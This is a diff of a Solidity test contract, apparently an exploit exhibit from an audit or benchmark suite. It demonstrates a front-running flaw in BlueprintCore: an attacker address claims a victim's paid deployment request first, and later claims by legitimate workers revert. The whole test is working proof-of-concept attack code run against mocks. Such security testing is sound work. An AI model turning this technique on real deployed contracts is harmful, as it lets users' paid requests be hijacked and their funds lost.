@@ -1,45 +1,65 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_446_L06_r1 is ExhibitHarness {
-    address internal constant ATTACKER = address(0xBAD);
-    address internal constant LEGIT_WORKER = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+    }
 
-    function _newIssuedRequest(bytes32 pid) internal returns (bytes32 req) {
-        req = blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "https://server.example");
+    function _createPaidRequest(address user, bytes32 pid, string memory proposal)
+        private
+        returns (bytes32)
+    {
+        vm.prank(user);
+        return blueprint.createAgentWithToken(
+            pid, proposal, address(0), "https://server.example", address(mockToken)
+        );
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        // Request 1: legitimate worker picks it up successfully before any attack.
+        address victim = address(0xBEEF);
+        address attacker = address(0xCAFE);
+        address worker = address(0x1234);
+
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+
+        _setupPayment();
+
+        mockToken.mint(victim, 1000e18);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), type(uint256).max);
+
+        // First paid request: legitimate worker claims it successfully (before probe).
         bytes32 pid1 = keccak256("project-one");
-        bytes32 req1 = _newIssuedRequest(pid1);
+        bytes32 req1 = _createPaidRequest(victim, pid1, "proposal-one");
         bytes memory data1 = abi.encodeWithSelector(
             BlueprintCore.submitDeploymentRequest.selector, pid1, req1
         );
-        vm.prank(LEGIT_WORKER);
-        bool okBefore = _probe("workerPickup", address(blueprint), data1);
-        assertTrue(okBefore, "legitimate pickup should succeed before attack");
+        vm.prank(worker);
+        bool okBefore = _probe("workerClaimsIssued", address(blueprint), data1);
+        assertTrue(okBefore, "before probe failed");
 
-        // Request 2: attacker front-runs and hijacks the issued request.
+        // Second paid request: attacker claims it before any legitimate worker.
         bytes32 pid2 = keccak256("project-two");
-        bytes32 req2 = _newIssuedRequest(pid2);
-        vm.prank(ATTACKER);
+        bytes32 req2 = _createPaidRequest(victim, pid2, "proposal-two");
+
+        vm.prank(attacker);
         blueprint.submitDeploymentRequest(pid2, req2);
 
-        (BlueprintCore.Status st, address picked) = blueprint.requestDeploymentStatus(req2);
-        assertEq(uint256(st), uint256(BlueprintCore.Status.Pickup), "attacker did not pick up request");
-        assertEq(picked, ATTACKER, "attacker not recorded as worker");
-
-        // Fresh legitimate pickup on the hijacked request must now revert.
+        // Fresh legitimate worker claim on the second request must now revert.
         bytes memory data2 = abi.encodeWithSelector(
             BlueprintCore.submitDeploymentRequest.selector, pid2, req2
         );
-        vm.prank(LEGIT_WORKER);
-        bool okAfter = _probe("workerPickup", address(blueprint), data2);
-        assertFalse(okAfter, "legitimate worker should be blocked after hijack");
+        vm.prank(worker);
+        bool okAfter = _probe("workerClaimsIssued", address(blueprint), data2);
+        assertFalse(okAfter, "after probe should revert");
     }
 }
